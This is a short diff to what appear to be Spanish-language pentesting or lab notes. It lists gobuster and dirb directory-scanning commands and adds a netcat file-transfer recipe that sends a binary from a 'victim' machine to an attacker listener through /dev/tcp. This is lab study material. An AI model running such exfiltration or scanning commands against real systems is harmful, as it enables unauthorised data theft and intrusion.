@@ -25,6 +25,10 @@
 
    - Gobuster: gobuster dir -r -u http://192.168.56.111 -w /usr/share/seclists/Discovery/Web-Content/common.txt -x txt,php,html
    - Dirb: dirb http://192.168.56.111/admin /usr/share/seclists/Discovery/Web-Content/common.txt  
+   - Transfencias de archivos con nc
+     Desde víctima:  $ cat /usr/bin/reset_root > /dev/tcp/192.168.56.101/9002<br>
+     Desde atacante: # nc -nlvp 9002 > reset_root
+
 
 5. Hacking
 
